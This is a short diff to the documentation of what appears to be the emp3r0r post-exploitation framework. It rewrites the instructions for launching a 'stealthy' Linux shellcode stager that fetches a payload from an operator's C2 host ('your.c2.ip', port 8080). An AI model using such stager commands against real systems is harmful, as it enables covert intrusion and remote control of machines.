@@ -123,10 +123,7 @@ On Linux targets, use the **`shellcode_stager`** for the best stealth. It loads 
 
 ```bash
 # From the emp3r0r console
-use shellcode_stager
-set DOWNLOAD_HOST your.c2.ip
-set DOWNLOAD_PORT 8080
-run
+shellcode_stager --DOWNLOAD_HOST your.c2.ip --DOWNLOAD_PORT 8080
 ```
 
 See the [Linux Stager](Linux-Stager) page for detailed instructions on using and customizing stagers.
